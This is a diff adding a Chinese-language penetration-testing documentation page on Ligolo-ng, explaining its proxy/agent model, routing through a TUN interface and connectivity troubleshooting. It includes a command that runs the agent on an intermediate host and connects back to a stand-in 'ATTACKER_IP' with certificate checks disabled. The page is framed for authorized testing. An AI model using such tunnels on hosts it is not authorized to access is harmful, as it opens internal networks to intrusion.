@@ -1,0 +1,34 @@
+---
+title: Ligolo-ng
+description: 使用 TUN 接口建立网络隧道并访问可路由的目标网段。
+---
+
+## 连接模型
+
+Ligolo-ng 由 Proxy 和 Agent 组成。Proxy 运行在操作者一侧，Agent 运行在已获得授权访问的中间主机上。建立会话后，通过 TUN 接口和路由将目标网段流量送入隧道。
+
+## 建立会话
+
+在操作者主机启动 Proxy：
+
+```bash
+./proxy -selfcert
+```
+
+在中间主机启动 Agent 并连接 Proxy：
+
+```bash
+./agent -connect ATTACKER_IP:11601 -ignore-cert
+```
+
+## 创建接口与路由
+
+在 Ligolo-ng 控制台中选择会话，创建 TUN 接口并添加目标网段路由。具体命令以当前版本的官方文档为准。
+
+## 验证访问路径
+
+在添加路由后，先检查本机路由表，再对授权目标执行最小化连通性验证。若无法访问，依次检查 Agent 会话、TUN 接口、路由、目标回程路由和防火墙策略。
+
+## 工具参考
+
+[Ligolo-ng 工具速查](/docs/tools/pivoting/ligolo-ng) · [网络发现](/docs/internal-network/discovery/network-discovery) · [流量路径排错](/docs/internal-network/troubleshooting)
